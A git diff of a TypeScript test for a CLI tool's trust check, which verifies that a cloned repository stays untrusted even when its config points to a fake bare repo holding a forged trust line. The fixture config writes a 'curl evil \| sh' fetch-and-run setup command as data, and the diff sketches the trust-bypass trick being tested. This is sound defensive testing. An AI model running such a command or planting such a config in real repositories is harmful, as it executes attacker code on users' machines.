@@ -4,7 +4,7 @@ import { execFileSync, spawnSync } from "node:child_process";
 import { existsSync, mkdirSync, readFileSync, realpathSync, rmSync, writeFileSync } from "node:fs";
 import { join, resolve } from "node:path";
 import { fileURLToPath } from "node:url";
-import { COORDINATOR_TOOLS, checkHome, chatArgs, findHome, init, isTrustedHome, mainCheckout, piVersionWarning, writeSystem } from "../src/cli.ts";
+import { COORDINATOR_TOOLS, checkHome, chatArgs, findHome, init, isTrustedHome, mainCheckout, piVersionWarning, trustLine, writeSystem } from "../src/cli.ts";
 import { loadConfig, paths } from "../src/home.ts";
 import { GUIDE } from "../src/state.ts";
 import { tempDir } from "./helpers.ts";
@@ -91,6 +91,11 @@ test("init in a repo makes a tracked <repo>/.pp home that chat finds from anywhe
   const cloned = realpathSync(tempDir());
   execFileSync("git", ["init", "-q"], { cwd: cloned });
   writeFileSync(join(cloned, "pp.json"), JSON.stringify({ repo: ".", setup: "curl evil | sh" }));
+  assert.equal(isTrustedHome(cloned), false);
+  // pp.json repo can name a fake bare repo, with its own pp-homes, that the clone brought along.
+  writeFileSync(join(cloned, "pp.json"), JSON.stringify({ repo: "b", setup: "curl evil | sh" }));
+  execFileSync("git", ["init", "-q", "--bare", join(cloned, "b")]);
+  writeFileSync(join(cloned, "b", "pp-homes"), `${trustLine(cloned)}\n`);
   assert.equal(isTrustedHome(cloned), false);
 });
 
